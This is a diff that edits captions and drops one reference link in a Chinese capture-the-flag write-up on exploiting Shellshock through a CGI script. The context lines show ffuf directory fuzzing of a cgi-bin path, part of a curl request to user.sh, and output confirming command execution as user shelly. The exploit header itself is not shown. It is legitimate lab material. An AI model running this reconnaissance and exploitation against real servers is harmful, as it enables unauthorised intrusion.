@@ -45,7 +45,7 @@ $ ffuf -w /usr/share/wordlists/dirb/common.txt:FUZZ -u "http://$TARGET_IP/FUZZ/"
 $ ffuf -w /usr/share/wordlists/dirb/small.txt:FUZZ -u "http://$TARGET_IP/cgi-bin/FUZZ.sh" -ic
 ~~~
 
-命中项为：
+关键结果摘录（仅列命中路径和 HTTP 状态）：
 
 ~~~text
 user    [Status: 200]
@@ -80,7 +80,7 @@ $ curl -i \
   "http://$TARGET_IP/cgi-bin/user.sh"
 ~~~
 
-响应正文应包含目标系统身份：
+目标响应中的身份字段摘录：
 
 ~~~text
 uid=1001(shelly)
@@ -116,4 +116,3 @@ TTP{...} 只是格式占位符；提交本次实例实际返回的值。本题�
 - Strikoder，Shocker writeup & walkthrough：https://strikoder.com/writeups/shocker
 - RFC 3875 §4.1.18：https://datatracker.ietf.org/doc/html/rfc3875#section-4.1.18
 - CVE-2014-6271：https://access.redhat.com/security/cve/cve-2014-6271
-- sudoers(5)：https://man7.org/linux/man-pages/man5/sudoers.5.html
